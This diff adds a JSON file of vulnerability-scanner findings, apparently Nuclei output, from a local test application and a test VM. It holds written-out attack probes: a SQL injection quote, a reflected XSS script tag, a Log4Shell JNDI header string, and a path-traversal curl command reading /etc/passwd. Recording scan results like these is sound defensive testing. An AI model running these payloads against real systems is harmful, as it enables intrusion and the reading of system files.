@@ -1,0 +1,95 @@
+[
+  {
+    "template-id": "sqlite-error-sqli",
+    "info": {
+      "name": "SQLite SQL Injection",
+      "author": ["pdteam"],
+      "severity": "high",
+      "description": "Detects SQLite syntax errors triggered by SQL injection payloads.",
+      "classification": {
+        "cwe-id": ["CWE-89"]
+      }
+    },
+    "type": "http",
+    "host": "http://localhost:3000",
+    "matched-at": "http://localhost:3000/rest/products/search?q='",
+    "extracted-results": [
+      "SQLITE_ERROR: incomplete input"
+    ],
+    "curl-command": "curl -X GET 'http://localhost:3000/rest/products/search?q=%27'"
+  },
+  {
+    "template-id": "reflected-xss",
+    "info": {
+      "name": "Reflected Cross Site Scripting",
+      "author": ["pdteam"],
+      "severity": "high",
+      "description": "Detects reflected XSS payloads echoed unescaped in HTTP response bodies."
+    },
+    "type": "http",
+    "host": "http://localhost:3000",
+    "matched-at": "http://localhost:3000/api/users/99/profile?name=%3Cscript%3Ealert(1)%3C/script%3E",
+    "extracted-results": [
+      "<script>alert(1)</script>"
+    ]
+  },
+  {
+    "template-id": "CVE-2021-44228",
+    "info": {
+      "name": "Apache Log4j2 Remote Code Execution (Log4Shell)",
+      "author": ["pdteam"],
+      "severity": "critical",
+      "description": "Apache Log4j2 <=2.14.1 JNDI features do not protect against attacker-controlled LDAP and other JNDI endpoints.",
+      "classification": {
+        "cve-id": "CVE-2021-44228",
+        "cwe-id": ["CWE-502"],
+        "cvss-score": 10.0
+      }
+    },
+    "type": "http",
+    "host": "http://localhost:3000",
+    "matched-at": "http://localhost:3000/api/Feedbacks/",
+    "extracted-results": [
+      "${jndi:ldap://127.0.0.1:1389/a}"
+    ],
+    "curl-command": "curl -X POST 'http://localhost:3000/api/Feedbacks/' -H 'X-Api-Version: ${jndi:ldap://127.0.0.1:1389/a}'"
+  },
+  {
+    "template-id": "CVE-2021-41773",
+    "info": {
+      "name": "Apache HTTP Server 2.4.49 Path Traversal",
+      "author": ["pdteam"],
+      "severity": "high",
+      "description": "A flaw was found in a change made to path normalization in Apache HTTP Server 2.4.49.",
+      "classification": {
+        "cve-id": "CVE-2021-41773",
+        "cwe-id": ["CWE-22"],
+        "cvss-score": 7.5
+      }
+    },
+    "type": "http",
+    "host": "http://localhost:3000",
+    "matched-at": "http://localhost:3000/cgi-bin/.%2e/.%2e/etc/passwd",
+    "curl-command": "curl -s 'http://localhost:3000/cgi-bin/.%2e/.%2e/etc/passwd'"
+  },
+  {
+    "template-id": "CVE-2023-38545",
+    "info": {
+      "name": "curl SOCKS5 Heap Buffer Overflow",
+      "author": ["pdteam"],
+      "severity": "critical",
+      "description": "This flaw makes curl overflow a heap based buffer in the SOCKS5 proxy handshake.",
+      "classification": {
+        "cve-id": "CVE-2023-38545",
+        "cwe-id": ["CWE-122"],
+        "cvss-score": 9.8
+      }
+    },
+    "type": "http",
+    "host": "http://intern-test-vm",
+    "matched-at": "http://intern-test-vm/api/proxy",
+    "extracted-results": [
+      "libcurl/8.3.0"
+    ]
+  }
+]
